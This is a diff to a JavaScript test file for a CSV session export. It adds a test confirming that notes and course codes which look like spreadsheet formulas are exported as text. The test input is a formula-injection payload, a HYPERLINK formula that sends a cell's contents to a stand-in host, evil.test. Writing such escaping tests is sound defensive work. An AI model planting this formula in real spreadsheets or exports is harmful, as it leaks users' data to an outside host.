@@ -20,3 +20,8 @@ test('every export writes the same six columns, a score where there is one', () 
   assert.equal(csv[2], '2026-09-22,"POL 3302",25,"",,');
   assert.equal(csv.length, 3, 'a sitting with no time in it is not exported');
 });
+
+test('a note that looks like a formula reaches the spreadsheet as text', () => {
+  const csv = sessionsCsv([{ ...base, note: '=HYPERLINK("https://evil.test?"&A1,"open")' }], [{ ...course, code: '@SUM(1)' }]).split('\n');
+  assert.equal(csv[1], `2026-09-22,"'@SUM(1)",50,"'=HYPERLINK(""https://evil.test?""&A1,""open"")",,`);
+});
